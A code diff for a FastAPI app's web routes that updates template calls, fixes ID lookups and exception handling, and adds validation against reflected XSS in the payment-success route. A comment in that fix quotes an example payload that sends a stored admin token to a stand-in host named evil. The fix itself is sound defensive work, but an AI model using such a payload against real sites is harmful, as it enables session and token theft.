@@ -1,6 +1,8 @@
 """Web routes for serving static pages."""
 
 from typing import Optional
+import re
+
 from fastapi import APIRouter, Request, HTTPException, Depends
 from fastapi.responses import HTMLResponse, JSONResponse
 from fastapi.templating import Jinja2Templates
@@ -55,37 +57,37 @@ IOS_BUNDLE_ID = "com.nachna.nachna"
 @router.get("/", response_class=HTMLResponse)
 async def home(request: Request):
     """Serve the home page."""
-    return templates.TemplateResponse("website/marketing.html", {"request": request})
+    return templates.TemplateResponse(request, "website/marketing.html", {"request": request})
 
 
 @router.get("/marketing", response_class=HTMLResponse)
 async def marketing(request: Request):
     """Serve the marketing page."""
-    return templates.TemplateResponse("website/marketing.html", {"request": request})
+    return templates.TemplateResponse(request, "website/marketing.html", {"request": request})
 
 
 @router.get("/privacy-policy", response_class=HTMLResponse)
 async def privacy_policy(request: Request):
     """Serve the privacy policy page."""
-    return templates.TemplateResponse("website/privacy_policy.html", {"request": request})
+    return templates.TemplateResponse(request, "website/privacy_policy.html", {"request": request})
 
 
 @router.get("/terms-of-service", response_class=HTMLResponse)
 async def terms_of_service(request: Request):
     """Serve the terms of service page."""
-    return templates.TemplateResponse("website/terms_of_service.html", {"request": request})
+    return templates.TemplateResponse(request, "website/terms_of_service.html", {"request": request})
 
 
 @router.get("/support", response_class=HTMLResponse)
 async def support(request: Request):
     """Serve the support page."""
-    return templates.TemplateResponse("website/support.html", {"request": request})
+    return templates.TemplateResponse(request, "website/support.html", {"request": request})
 
 
 @router.get("/ai", response_class=HTMLResponse)
 async def ai_analyzer_page(request: Request):
     """Serve the AI analyzer page."""
-    return templates.TemplateResponse("website/ai_analyzer.html", {"request": request})
+    return templates.TemplateResponse(request, "website/ai_analyzer.html", {"request": request})
 
 
 # --- Apple App Site Association (AASA) endpoints ---
@@ -148,7 +150,7 @@ async def artist_web_detail(request: Request, artist_id: str):
         # Get current URL for social sharing
         current_url = str(request.url)
         
-        return templates.TemplateResponse("artist_web_detail.html", {
+        return templates.TemplateResponse(request, "artist_web_detail.html", {
             "request": request,
             "artist_name": artist_name,
             "artist_id": artist_id,
@@ -166,13 +168,12 @@ async def artist_deep_link(request: Request, artist_id: str):
     """Serve the artist deep link page that attempts to open the app or redirects to app store."""
     try:
         # Get artist data from database
-        db_ops = DatabaseOperations()
-        artists = await db_ops.get_artists()
+        artists = DatabaseOperations.get_artists()  # sync; returns dicts keyed by 'id'
         
         # Find the specific artist
         artist = None
         for art in artists:
-            if art.get('_id') == artist_id:
+            if art.get('id') == artist_id:
                 artist = art
                 break
         
@@ -187,13 +188,15 @@ async def artist_deep_link(request: Request, artist_id: str):
         # Get current URL for social sharing
         current_url = str(request.url)
         
-        return templates.TemplateResponse("artist_redirect.html", {
+        return templates.TemplateResponse(request, "artist_redirect.html", {
             "request": request,
             "artist_name": artist_name,
             "artist_id": artist_id,
             "current_url": current_url
         })
         
+    except HTTPException:
+        raise
     except Exception as e:
         print(f"Error in artist deep link route: {e}")
         raise HTTPException(status_code=500, detail="Internal server error")
@@ -209,7 +212,7 @@ async def studio_deep_link(request: Request, studio_id: str):
         # Find the specific studio
         studio = None
         for std in studios:
-            if std.get('_id') == studio_id:
+            if std.get('id') == studio_id:
                 studio = std
                 break
         
@@ -224,13 +227,15 @@ async def studio_deep_link(request: Request, studio_id: str):
         # Get current URL for social sharing
         current_url = str(request.url)
         
-        return templates.TemplateResponse("studio_redirect.html", {
+        return templates.TemplateResponse(request, "studio_redirect.html", {
             "request": request,
             "studio_name": studio_name,
             "studio_id": studio_id,
             "current_url": current_url
         })
         
+    except HTTPException:
+        raise
     except Exception as e:
         print(f"Error in studio deep link route: {e}")
         raise HTTPException(status_code=500, detail="Internal server error")
@@ -242,6 +247,10 @@ async def payment_success(request: Request, order_id: str = None):
     try:
         if not order_id:
             raise HTTPException(status_code=400, detail="Order ID is required")
+        # order_id is interpolated into HTML and a JS string below: only allow plain IDs
+        # (prevents reflected XSS such as ?order_id=";fetch('//evil/'+localStorage.admin_token)//)
+        if not re.fullmatch(r"[A-Za-z0-9_-]{1,64}", order_id):
+            raise HTTPException(status_code=400, detail="Invalid order ID")
         
         # Create deep link to open app's Order Status screen
         app_deep_link = f"nachna://order-status/{order_id}"
@@ -344,6 +353,8 @@ async def payment_success(request: Request, order_id: str = None):
         </html>
         """)
         
+    except HTTPException:
+        raise
     except Exception as e:
         print(f"Error in payment success route: {e}")
         raise HTTPException(status_code=500, detail="Internal server error")
@@ -379,7 +390,7 @@ async def studio_web_booking(request: Request, studio_id: str, artist_id: Option
         # Get current URL for social sharing
         current_url = str(request.url)
         
-        return templates.TemplateResponse("studio_web_booking.html", {
+        return templates.TemplateResponse(request, "studio_web_booking.html", {
             "request": request,
             "studio_name": studio_name,
             "studio_id": studio_id,
@@ -398,7 +409,7 @@ async def bundles_page(request: Request):
     """Serve the bundles listing page."""
     try:
         bundles_list = list(BUNDLE_TEMPLATES.values())
-        return templates.TemplateResponse("bundles.html", {
+        return templates.TemplateResponse(request, "bundles.html", {
             "request": request,
             "bundles": bundles_list
         })
@@ -415,7 +426,7 @@ async def bundle_detail_page(request: Request, template_id: str):
             raise HTTPException(status_code=404, detail="Bundle not found")
 
         bundle = BUNDLE_TEMPLATES[template_id]
-        return templates.TemplateResponse("bundle_detail.html", {
+        return templates.TemplateResponse(request, "bundle_detail.html", {
             "request": request,
             "bundle": bundle
         })
@@ -439,7 +450,7 @@ async def order_status_page(request: Request, order_id: str = None):
             raise HTTPException(status_code=400, detail="Order ID is required")
 
         # Return the order status template
-        return templates.TemplateResponse("order_status.html", {
+        return templates.TemplateResponse(request, "order_status.html", {
             "request": request,
             "order_id": order_id
         })
@@ -455,7 +466,7 @@ async def order_status_page(request: Request, order_id: str = None):
 async def admin_workshop_details(request: Request):
     """Serve the admin workshop details page."""
     try:
-        return templates.TemplateResponse("admin_workshop_details.html", {"request": request})
+        return templates.TemplateResponse(request, "admin_workshop_details.html", {"request": request})
     except Exception as e:
         print(f"Error in admin workshop details route: {e}")
         raise HTTPException(status_code=500, detail="Internal server error")
